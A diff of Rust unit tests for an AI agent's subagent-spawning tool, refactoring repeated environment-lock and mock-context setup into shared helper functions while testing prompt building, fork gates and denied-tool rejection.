         let saved_steer = std::env::var("LINGXI_SUBAGENT_STEER").ok();
         std::env::remove_var("LINGXI_SUBAGENT_STEER");
@@ -8379,9 +7436,7 @@ If more agents are genuinely needed, ask the user to raise LINGXI_MAX_SUBAGENTS_
     // prompt`, or the `Example usage:` blocks.
     #[test]
     fn build_prompt_lean_gate_selects_short_or_long_arm() {
-        let _g = AGENT_PROMPT_ENV_LOCK
-            .lock()
-            .unwrap_or_else(|e| e.into_inner());
+        let _g = prompt_env_lock();
         std::env::set_var("LINGXI_FORK_SUBAGENT", "0");
         let agents = prompt_agents();
 
@@ -8415,9 +7470,7 @@ If more agents are genuinely needed, ask the user to raise LINGXI_MAX_SUBAGENTS_
     // accepted naming divergence (the SHORT arm already does this).
     #[test]
     fn build_prompt_long_arm_spine_is_byte_exact() {
-        let _g = AGENT_PROMPT_ENV_LOCK
-            .lock()
-            .unwrap_or_else(|e| e.into_inner());
+        let _g = prompt_env_lock();
         std::env::set_var("LINGXI_FORK_SUBAGENT", "0");
         let long = AgentTool::build_prompt(&prompt_agents(), &[], false, LONG_MODEL, true);
         assert!(
@@ -8466,9 +7519,7 @@ If more agents are genuinely needed, ask the user to raise LINGXI_MAX_SUBAGENTS_
     // prompt) — it just wasn't consulted here.
     #[test]
     fn build_prompt_319_delegation_guidance_is_shared_across_steers() {
-        let _g = AGENT_PROMPT_ENV_LOCK
-            .lock()
-            .unwrap_or_else(|e| e.into_inner());
+        let _g = prompt_env_lock();
         std::env::remove_var("LINGXI_SUBAGENT_STEER");
         let agents = prompt_agents();
         let default_steer = AgentTool::build_prompt(&agents, &[], false, LEAN_MODEL, true);
@@ -8498,9 +7549,7 @@ If more agents are genuinely needed, ask the user to raise LINGXI_MAX_SUBAGENTS_
     // dropped entirely (`${!n?"":…}`). 2.1.220 had neither arm.
     #[test]
     fn build_prompt_requires_subagent_type_when_general_purpose_is_unavailable() {
-        let _g = AGENT_PROMPT_ENV_LOCK
-            .lock()
-            .unwrap_or_else(|e| e.into_inner());
+        let _g = prompt_env_lock();
         std::env::set_var("LINGXI_FORK_SUBAGENT", "0");
         let agents = vec![lingxi_core::host::subagent_spawn::SubagentListingEntry {
             agent_type: "Explore".into(),
@@ -8541,9 +7590,7 @@ If more agents are genuinely needed, ask the user to raise LINGXI_MAX_SUBAGENTS_
     async fn call_rejects_omitted_subagent_type_when_general_purpose_is_unavailable() {
         // With `LINGXI_FORK_SUBAGENT` ON an omitted subagent_type takes the FORK
         // path, not this one — serialize against the gate-ON tests.
-        let _g = AGENT_PROMPT_ENV_LOCK
-            .lock()
-            .unwrap_or_else(|e| e.into_inner());
+        let _g = prompt_env_lock();
         std::env::remove_var("LINGXI_FORK_SUBAGENT");
         let spawner = arc_mock_spawner();
         spawner.set_agent_listing(vec![
@@ -8560,18 +7607,13 @@ If more agents are genuinely needed, ask the user to raise LINGXI_MAX_SUBAGENTS_
                 tools_description: "All tools except Edit".into(),
             },
         ]);
-        let bctx = wired_ctx(
-            spawner.clone(),
-            arc_mock_task_registry(),
-            arc_mock_mailbox(),
-            arc_mock_budget(u64::MAX),
-        );
+        let bctx = ctx_with_spawner(spawner.clone());
         let tool = AgentTool::new(bctx);
         let input = serde_json::json!({
             "description": "desc here",
             "prompt": "do a thing"
         });
-        let ctx = fresh_ctx_with_registry(Arc::new(ToolRegistry::new()));
+        let ctx = fresh_agent_ctx();
         let err = tool.call(input, ctx, fresh_tx()).await.unwrap_err();
         match err {
             ToolError::InvalidInput(msg) => assert_eq!(
@@ -8583,17 +7625,7 @@ If more agents are genuinely needed, ask the user to raise LINGXI_MAX_SUBAGENTS_
         assert!(spawner.invocations().is_empty());
     }
 
-    // 2.1.238 @290291941 / @292890415 (0 hits in 2.1.220): a BUILT-IN agent whose
-    // every permitted tool is denied is dropped from `$Gr`'s available set and
-    // asking for it raises `hdr`'s message with
-    // `de("subagent_launch","subagent_type_tools_denied")`.
-    #[tokio::test]
-    #[allow(clippy::await_holding_lock)] // brief; serializes the fork-gate env var
-    async fn call_rejects_an_agent_type_whose_every_tool_is_denied() {
-        let _g = AGENT_PROMPT_ENV_LOCK
-            .lock()
-            .unwrap_or_else(|e| e.into_inner());
-        std::env::remove_var("LINGXI_FORK_SUBAGENT");
+    fn spawner_with_denied_statusline() -> Arc<MockSubagentSpawner> {
         let spawner = arc_mock_spawner();
         spawner.set_tools_denied_agent_types(vec!["statusline-setup".to_string()]);
         spawner.set_agent_listing(vec![
@@ -8610,19 +7642,27 @@ If more agents are genuinely needed, ask the user to raise LINGXI_MAX_SUBAGENTS_
                 tools_description: "Read, Edit".into(),
             },
         ]);
-        let bctx = wired_ctx(
-            spawner.clone(),
-            arc_mock_task_registry(),
-            arc_mock_mailbox(),
-            arc_mock_budget(u64::MAX),
-        );
+        spawner
+    }
+
+    // 2.1.238 @290291941 / @292890415 (0 hits in 2.1.220): a BUILT-IN agent whose
+    // every permitted tool is denied is dropped from `$Gr`'s available set and
+    // asking for it raises `hdr`'s message with
+    // `de("subagent_launch","subagent_type_tools_denied")`.
+    #[tokio::test]
+    #[allow(clippy::await_holding_lock)] // brief; serializes the fork-gate env var
+    async fn call_rejects_an_agent_type_whose_every_tool_is_denied() {
+        let _g = prompt_env_lock();
+        std::env::remove_var("LINGXI_FORK_SUBAGENT");
+        let spawner = spawner_with_denied_statusline();
+        let bctx = ctx_with_spawner(spawner.clone());
         let tool = AgentTool::new(bctx);
         let input = serde_json::json!({
             "description": "desc here",
             "prompt": "do a thing",
             "subagent_type": "statusline-setup"
         });
-        let ctx = fresh_ctx_with_registry(Arc::new(ToolRegistry::new()));
+        let ctx = fresh_agent_ctx();
         let err = tool.call(input, ctx, fresh_tx()).await.unwrap_err();
         match err {
             ToolError::InvalidInput(msg) => assert_eq!(
@@ -8640,39 +7680,17 @@ If more agents are genuinely needed, ask the user to raise LINGXI_MAX_SUBAGENTS_
     #[tokio::test]
     #[allow(clippy::await_holding_lock)] // brief; serializes the fork-gate env var
     async fn tools_denied_types_are_absent_from_the_available_agents_tail() {
-        let _g = AGENT_PROMPT_ENV_LOCK
-            .lock()
-            .unwrap_or_else(|e| e.into_inner());
+        let _g = prompt_env_lock();
         std::env::remove_var("LINGXI_FORK_SUBAGENT");
-        let spawner = arc_mock_spawner();
-        spawner.set_tools_denied_agent_types(vec!["statusline-setup".to_string()]);
-        spawner.set_agent_listing(vec![
-            lingxi_core::host::subagent_spawn::SubagentListingEntry {
-                agent_type: "general-purpose".into(),
-                when_to_use: "anything".into(),
-                when_to_use_lean: None,
-                tools_description: "All tools".into(),
-            },
-            lingxi_core::host::subagent_spawn::SubagentListingEntry {
-                agent_type: "statusline-setup".into(),
-                when_to_use: "status line".into(),
-                when_to_use_lean: None,
-                tools_description: "Read, Edit".into(),
-            },
-        ]);
-        let bctx = wired_ctx(
-            spawner.clone(),
-            arc_mock_task_registry(),
-            arc_mock_mailbox(),
-            arc_mock_budget(u64::MAX),
-        );
+        let spawner = spawner_with_denied_statusline();
+        let bctx = ctx_with_spawner(spawner.clone());
         let tool = AgentTool::new(bctx);
         let input = serde_json::json!({
             "description": "desc here",
             "prompt": "do a thing",
             "subagent_type": "nope-not-here"
         });
-        let ctx = fresh_ctx_with_registry(Arc::new(ToolRegistry::new()));
+        let ctx = fresh_agent_ctx();
         let err = tool.call(input, ctx, fresh_tx()).await.unwrap_err();
         match err {
             ToolError::InvalidInput(msg) => assert_eq!(
@@ -8688,24 +7706,17 @@ If more agents are genuinely needed, ask the user to raise LINGXI_MAX_SUBAGENTS_
     #[tokio::test]
     #[allow(clippy::await_holding_lock)] // brief; serializes the fork-gate env var
     async fn empty_tools_denied_set_changes_nothing() {
-        let _g = AGENT_PROMPT_ENV_LOCK
-            .lock()
-            .unwrap_or_else(|e| e.into_inner());
+        let _g = prompt_env_lock();
         std::env::remove_var("LINGXI_FORK_SUBAGENT");
         let spawner = arc_mock_spawner();
-        let bctx = wired_ctx(
-            spawner.clone(),
-            arc_mock_task_registry(),
-            arc_mock_mailbox(),
-            arc_mock_budget(u64::MAX),
-        );
+        let bctx = ctx_with_spawner(spawner.clone());
         let tool = AgentTool::new(bctx);
         let input = serde_json::json!({
             "description": "desc here",
             "prompt": "do a thing",
             "subagent_type": "my-custom-project-agent"
         });
-        let ctx = fresh_ctx_with_registry(Arc::new(ToolRegistry::new()));
+        let ctx = fresh_agent_ctx();
         let err = tool.call(input, ctx, fresh_tx()).await.unwrap_err();
         match err {
             ToolError::InvalidInput(msg) => assert_eq!(
@@ -8721,9 +7732,7 @@ If more agents are genuinely needed, ask the user to raise LINGXI_MAX_SUBAGENTS_
     // non-coordinator SHORT form carries `## When to use`.
     #[test]
     fn build_prompt_coordinator_branch_is_slim() {
-        let _g = AGENT_PROMPT_ENV_LOCK
-            .lock()
-            .unwrap_or_else(|e| e.into_inner());
+        let _g = prompt_env_lock();
         let agents = vec![lingxi_core::host::subagent_spawn::SubagentListingEntry {
             agent_type: "general-purpose".into(),
             when_to_use: "anything".into(),
@@ -8747,9 +7756,7 @@ If more agents are genuinely needed, ask the user to raise LINGXI_MAX_SUBAGENTS_
     // content and position.
     #[test]
     fn build_prompt_carries_agent_definition_bullet() {
-        let _g = AGENT_PROMPT_ENV_LOCK
-            .lock()
-            .unwrap_or_else(|e| e.into_inner());
+        let _g = prompt_env_lock();
         std::env::set_var("LINGXI_FORK_SUBAGENT", "0");
         let agents = vec![lingxi_core::host::subagent_spawn::SubagentListingEntry {
             agent_type: "general-purpose".into(),
@@ -8776,9 +7783,7 @@ If more agents are genuinely needed, ask the user to raise LINGXI_MAX_SUBAGENTS_
     // prompt env lock (the subscription global is process-wide).
     #[test]
     fn build_prompt_pro_plan_gate() {
-        let _g = AGENT_PROMPT_ENV_LOCK
-            .lock()
-            .unwrap_or_else(|e| e.into_inner());
+        let _g = prompt_env_lock();
         let agents = vec![lingxi_core::host::subagent_spawn::SubagentListingEntry {
             agent_type: "general-purpose".into(),
             when_to_use: "anything".into(),
@@ -8833,9 +7838,7 @@ If more agents are genuinely needed, ask the user to raise LINGXI_MAX_SUBAGENTS_
     // A non-pro tier (e.g. max) does NOT trip the pro gate.
     #[test]
     fn build_prompt_non_pro_tier_no_gate() {
-        let _g = AGENT_PROMPT_ENV_LOCK
-            .lock()
-            .unwrap_or_else(|e| e.into_inner());
+        let _g = prompt_env_lock();
         let agents = vec![lingxi_core::host::subagent_spawn::SubagentListingEntry {
             agent_type: "general-purpose".into(),
             when_to_use: "anything".into(),
@@ -8862,9 +7865,7 @@ If more agents are genuinely needed, ask the user to raise LINGXI_MAX_SUBAGENTS_
     // env lock because `LINGXI_FORK_SUBAGENT` is process-wide.
     #[test]
     fn build_prompt_fork_gate() {
-        let _g = AGENT_PROMPT_ENV_LOCK
-            .lock()
-            .unwrap_or_else(|e| e.into_inner());
+        let _g = prompt_env_lock();
         let agents = vec![lingxi_core::host::subagent_spawn::SubagentListingEntry {
             agent_type: "general-purpose".into(),
             when_to_use: "anything".into(),
@@ -8916,9 +7917,7 @@ If more agents are genuinely needed, ask the user to raise LINGXI_MAX_SUBAGENTS_
     // Background execution is a separate gate, covered by core's native matrix.
     #[test]
     fn build_prompt_fork_gate_defaults_on_when_non_interactive() {
-        let _g = AGENT_PROMPT_ENV_LOCK
-            .lock()
-            .unwrap_or_else(|e| e.into_inner());
+        let _g = prompt_env_lock();
         let agents = vec![lingxi_core::host::subagent_spawn::SubagentListingEntry {
             agent_type: "general-purpose".into(),
             when_to_use: "anything".into(),
@@ -8951,9 +7950,7 @@ If more agents are genuinely needed, ask the user to raise LINGXI_MAX_SUBAGENTS_
 
     #[tokio::test]
     async fn build_prompt_fork_gate_is_available_in_both_task_local_session_modes() {
-        let _g = AGENT_PROMPT_ENV_LOCK
-            .lock()
-            .unwrap_or_else(|e| e.into_inner());
+        let _g = prompt_env_lock();
         let agents = vec![lingxi_core::host::subagent_spawn::SubagentListingEntry {
             agent_type: "general-purpose".into(),
             when_to_use: "anything".into(),
@@ -8998,9 +7995,7 @@ If more agents are genuinely needed, ask the user to raise LINGXI_MAX_SUBAGENTS_
     // prompt carries no per-tool MCP-servers section regardless of registry.
     #[test]
     fn build_prompt_omits_fabricated_mcp_servers_note() {
-        let _g = AGENT_PROMPT_ENV_LOCK
-            .lock()
-            .unwrap_or_else(|e| e.into_inner());
+        let _g = prompt_env_lock();
         let agents = vec![lingxi_core::host::subagent_spawn::SubagentListingEntry {
             agent_type: "general-purpose".into(),
             when_to_use: "anything".into(),
@@ -9025,9 +8020,7 @@ If more agents are genuinely needed, ask the user to raise LINGXI_MAX_SUBAGENTS_
     // orchestrator's per-turn `<system-reminder>` attachment).
     #[test]
     fn build_prompt_ignores_removed_inline_catalog_env_override() {
-        let _g = AGENT_PROMPT_ENV_LOCK
-            .lock()
-            .unwrap_or_else(|e| e.into_inner());
+        let _g = prompt_env_lock();
         std::env::set_var("LINGXI_FORK_SUBAGENT", "0");
         std::env::set_var("LINGXI_AGENT_LIST_IN_MESSAGES", "false");
 
@@ -9131,14 +8124,9 @@ If more agents are genuinely needed, ask the user to raise LINGXI_MAX_SUBAGENTS_
     #[tokio::test]
     async fn empty_prompt_now_succeeds() {
         let spawner = arc_mock_spawner();
-        let bctx = wired_ctx(
-            spawner.clone(),
-            arc_mock_task_registry(),
-            arc_mock_mailbox(),
-            arc_mock_budget(u64::MAX),
-        );
+        let bctx = ctx_with_spawner(spawner.clone());
         let tool = AgentTool::new(bctx);
-        let ctx = fresh_ctx_with_registry(Arc::new(ToolRegistry::new()));
+        let ctx = fresh_agent_ctx();
         // Whitespace-only prompt — claude-code accepts it (no validation).
         let input = json!({
             "description": "d",
@@ -9177,14 +8165,9 @@ If more agents are genuinely needed, ask the user to raise LINGXI_MAX_SUBAGENTS_
             1234, // total_duration_ms
             42,   // total_tokens
         );
-        let bctx = wired_ctx(
-            spawner.clone(),
-            arc_mock_task_registry(),
-            arc_mock_mailbox(),
-            arc_mock_budget(u64::MAX),
-        );
+        let bctx = ctx_with_spawner(spawner.clone());
         let tool = AgentTool::new(bctx);
-        let ctx = fresh_ctx_with_registry(Arc::new(ToolRegistry::new()));
+        let ctx = fresh_agent_ctx();
         let input = json!({
             "description": "d",
             "subagent_type": "general-purpose",
@@ -9281,7 +8264,7 @@ If more agents are genuinely needed, ask the user to raise LINGXI_MAX_SUBAGENTS_
         );
         let bctx = wired_ctx_with_bus(spawner, bus).await;
         let tool = AgentTool::new(bctx);
-        let ctx = fresh_ctx_with_registry(Arc::new(ToolRegistry::new()));
+        let ctx = fresh_agent_ctx();
         let input = json!({
             "description": "d",
             "subagent_type": "general-purpose",
@@ -9356,7 +8339,7 @@ If more agents are genuinely needed, ask the user to raise LINGXI_MAX_SUBAGENTS_
         );
         let bctx = wired_ctx_with_bus(spawner, bus).await;
         let tool = AgentTool::new(bctx);
-        let ctx = fresh_ctx_with_registry(Arc::new(ToolRegistry::new()));
+        let ctx = fresh_agent_ctx();
         let result = tool
             .call(
                 json!({ "description": "d", "subagent_type": "general-purpose", "prompt": "go", "run_in_background": false }),
@@ -9397,14 +8380,9 @@ If more agents are genuinely needed, ask the user to raise LINGXI_MAX_SUBAGENTS_
             5,
             99,
         );
-        let bctx = wired_ctx(
-            spawner.clone(),
-            arc_mock_task_registry(),
-            arc_mock_mailbox(),
-            arc_mock_budget(u64::MAX),
-        );
+        let bctx = ctx_with_spawner(spawner.clone());
         let tool = AgentTool::new(bctx);
-        let ctx = fresh_ctx_with_registry(Arc::new(ToolRegistry::new()));
+        let ctx = fresh_agent_ctx();
         let input = json!({
             "description": "d",
             "subagent_type": "Explore",
@@ -9446,14 +8424,9 @@ If more agents are genuinely needed, ask the user to raise LINGXI_MAX_SUBAGENTS_
             0,
             0,
         );
-        let bctx = wired_ctx(
-            spawner.clone(),
-            arc_mock_task_registry(),
-            arc_mock_mailbox(),
-            arc_mock_budget(u64::MAX),
-        );
+        let bctx = ctx_with_spawner(spawner.clone());
         let tool = AgentTool::new(bctx);
-        let ctx = fresh_ctx_with_registry(Arc::new(ToolRegistry::new()));
+        let ctx = fresh_agent_ctx();
         let input = json!({
             "description": "d",
             "subagent_type": "general-purpose",
@@ -9640,20 +8613,13 @@ If more agents are genuinely needed, ask the user to raise LINGXI_MAX_SUBAGENTS_
     async fn native_319_background_worker_uses_owning_session_for_nested_spawns() {
         use lingxi_core::host::tool_invoker::{SubagentInvocationContext, ToolInvoker};
 
-        let _guard = AGENT_PROMPT_ENV_LOCK
-            .lock()
-            .unwrap_or_else(|error| error.into_inner());
+        let _guard = prompt_env_lock();
         let _fork = EnvVarRestore::set("LINGXI_FORK_SUBAGENT", "");
         let _background = EnvVarRestore::set("LINGXI_DISABLE_BACKGROUND_TASKS", "false");
         for interactive in [false, true] {
             for requested in [None, Some(false), Some(true)] {
                 let spawner = arc_mock_spawner();
-                let tool = AgentTool::new(wired_ctx(
-                    spawner.clone(),
-                    arc_mock_task_registry(),
-                    arc_mock_mailbox(),
-                    arc_mock_budget(u64::MAX),
-                ));
+                let tool = AgentTool::new(ctx_with_spawner(spawner.clone()));
                 let mut registry = ToolRegistry::new();
                 registry.register_builtin(Arc::new(tool));
                 let invoker =
@@ -9711,19 +8677,12 @@ If more agents are genuinely needed, ask the user to raise LINGXI_MAX_SUBAGENTS_
 
     #[tokio::test]
     async fn native_319_effort_reaches_sync_and_async_spawns_and_forks_inherit() {
-        let _guard = AGENT_PROMPT_ENV_LOCK
-            .lock()
-            .unwrap_or_else(|error| error.into_inner());
+        let _guard = prompt_env_lock();
         let _fork = EnvVarRestore::set("LINGXI_FORK_SUBAGENT", "false");
         for background in [false, true] {
             let spawner = arc_mock_spawner();
-            let tool = AgentTool::new(wired_ctx(
-                spawner.clone(),
-                arc_mock_task_registry(),
-                arc_mock_mailbox(),
-                arc_mock_budget(u64::MAX),
-            ));
-            let ctx = fresh_ctx_with_registry(Arc::new(ToolRegistry::new()));
+            let tool = AgentTool::new(ctx_with_spawner(spawner.clone()));
+            let ctx = fresh_agent_ctx();
             tool.call(json!({"description":"audit","prompt":"inspect","effort":"xhigh","run_in_background":background}), ctx, fresh_tx()).await.unwrap();
             assert_eq!(
                 spawner.invocations()[0].request.effort,
@@ -9732,13 +8691,8 @@ If more agents are genuinely needed, ask the user to raise LINGXI_MAX_SUBAGENTS_
         }
         let _fork = EnvVarRestore::set("LINGXI_FORK_SUBAGENT", "true");
         let spawner = arc_mock_spawner();
-        let tool = AgentTool::new(wired_ctx(
-            spawner.clone(),
-            arc_mock_task_registry(),
-            arc_mock_mailbox(),
-            arc_mock_budget(u64::MAX),
-        ));
-        let mut ctx = fresh_ctx_with_registry(Arc::new(ToolRegistry::new()));
+        let tool = AgentTool::new(ctx_with_spawner(spawner.clone()));
+        let mut ctx = fresh_agent_ctx();
         ctx.fork_parent_effort = Some(json!("high"));
         ctx.fork_parent_system_prompt = Some(source_text_projection("parent system"));
         let result = tool.call(json!({"description":"audit","prompt":"inspect","subagent_type":"fork","effort":"low"}), ctx, fresh_tx()).await.unwrap();
@@ -9900,14 +8854,9 @@ If more agents are genuinely needed, ask the user to raise LINGXI_MAX_SUBAGENTS_
             0,
             0,
         );
-        let bctx = wired_ctx(
-            spawner.clone(),
-            arc_mock_task_registry(),
-            arc_mock_mailbox(),
-            arc_mock_budget(u64::MAX),
-        );
+        let bctx = ctx_with_spawner(spawner.clone());
         let tool = AgentTool::new(bctx);
-        let ctx = fresh_ctx_with_registry(Arc::new(ToolRegistry::new()));
+        let ctx = fresh_agent_ctx();
         let result = tool
             .call(
                 json!({
@@ -9964,14 +8913,9 @@ If more agents are genuinely needed, ask the user to raise LINGXI_MAX_SUBAGENTS_
             0,
             0,
         );
-        let bctx = wired_ctx(
-            spawner.clone(),
-            arc_mock_task_registry(),
-            arc_mock_mailbox(),
-            arc_mock_budget(u64::MAX),
-        );
+        let bctx = ctx_with_spawner(spawner.clone());
         let tool = AgentTool::new(bctx);
-        let ctx = fresh_ctx_with_registry(Arc::new(ToolRegistry::new()));
+        let ctx = fresh_agent_ctx();
         let result = tool
             .call(
                 json!({
@@ -10001,14 +8945,9 @@ If more agents are genuinely needed, ask the user to raise LINGXI_MAX_SUBAGENTS_
         // the gate hard-errors listing the missing pattern + "none".
         let spawner = arc_mock_spawner();
         spawner.script_required_mcp_servers(vec!["github".to_string()]);
-        let bctx = wired_ctx(
-            spawner.clone(),
-            arc_mock_task_registry(),
-            arc_mock_mailbox(),
-            arc_mock_budget(u64::MAX),
-        );
+        let bctx = ctx_with_spawner(spawner.clone());
         let tool = AgentTool::new(bctx);
-        let ctx = fresh_ctx_with_registry(Arc::new(ToolRegistry::new()));
+        let ctx = fresh_agent_ctx();
         let input = json!({
             "description": "d",
             "subagent_type": "general-purpose",
@@ -10037,14 +8976,9 @@ If more agents are genuinely needed, ask the user to raise LINGXI_MAX_SUBAGENTS_
     async fn no_required_mcp_servers_skips_gate() {
         // Default: empty required_mcp_servers → gate skipped → spawn proceeds.
         let spawner = arc_mock_spawner();
-        let bctx = wired_ctx(
-            spawner.clone(),
-            arc_mock_task_registry(),
-            arc_mock_mailbox(),
-            arc_mock_budget(u64::MAX),
-        );
+        let bctx = ctx_with_spawner(spawner.clone());
         let tool = AgentTool::new(bctx);
-        let ctx = fresh_ctx_with_registry(Arc::new(ToolRegistry::new()));
+        let ctx = fresh_agent_ctx();
         let input = json!({
             "description": "d",
             "subagent_type": "general-purpose",
@@ -10164,9 +9098,7 @@ If more agents are genuinely needed, ask the user to raise LINGXI_MAX_SUBAGENTS_
     async fn g11_emits_selected_and_completed_with_claude_fields() {
         // Other fork tests force asynchronous dispatch with this process
         // flag. This assertion needs the completed foreground result.
-        let _guard = AGENT_PROMPT_ENV_LOCK
-            .lock()
-            .unwrap_or_else(|error| error.into_inner());
+        let _guard = prompt_env_lock();
         let _fork = EnvVarRestore::set("LINGXI_FORK_SUBAGENT", "false");
         let sink = Arc::new(InMemorySink::new());
         let bus = Arc::new(AnalyticsBus::new());
@@ -10198,7 +9130,7 @@ If more agents are genuinely needed, ask the user to raise LINGXI_MAX_SUBAGENTS_
 
         let bctx = wired_ctx_with_bus(spawner, bus).await;
         let tool = AgentTool::new(bctx);
-        let ctx = fresh_ctx_with_registry(Arc::new(ToolRegistry::new()));
+        let ctx = fresh_agent_ctx();
         tool.call(
             json!({
                 "description": "d",
@@ -10267,7 +9199,7 @@ If more agents are genuinely needed, ask the user to raise LINGXI_MAX_SUBAGENTS_
         let spawner = arc_mock_spawner(); // default Completed → last_request_id None
         let bctx = wired_ctx_with_bus(spawner, bus).await;
         let tool = AgentTool::new(bctx);
-        let ctx = fresh_ctx_with_registry(Arc::new(ToolRegistry::new()));
+        let ctx = fresh_agent_ctx();
         tool.call(
             json!({ "description": "d", "subagent_type": "general-purpose", "prompt": "go" }),
             ctx,
@@ -10294,23 +9226,16 @@ If more agents are genuinely needed, ask the user to raise LINGXI_MAX_SUBAGENTS_
         // Serialize with the test that deliberately enables it; otherwise this
         // async-path assertion can be rerouted through the synchronous branch
         // when the test binary runs cases in parallel.
-        let _g = AGENT_PROMPT_ENV_LOCK
-            .lock()
-            .unwrap_or_else(|e| e.into_inner());
+        let _g = prompt_env_lock();
         std::env::remove_var("LINGXI_DISABLE_BACKGROUND_TASKS");
         let spawner = arc_mock_spawner();
         // Exercise the DEFAULT (unwired) spawn_async stub — production wires it
         // (BackgroundAgentSpawner), but a host that doesn't must still surface a
         // clear error rather than silently running sync.
         spawner.set_async_unwired();
-        let bctx = wired_ctx(
-            spawner.clone(),
-            arc_mock_task_registry(),
-            arc_mock_mailbox(),
-            arc_mock_budget(u64::MAX),
-        );
+        let bctx = ctx_with_spawner(spawner.clone());
         let tool = AgentTool::new(bctx);
-        let ctx = fresh_ctx_with_registry(Arc::new(ToolRegistry::new()));
+        let ctx = fresh_agent_ctx();
         let err = tool
             .call(
                 json!({
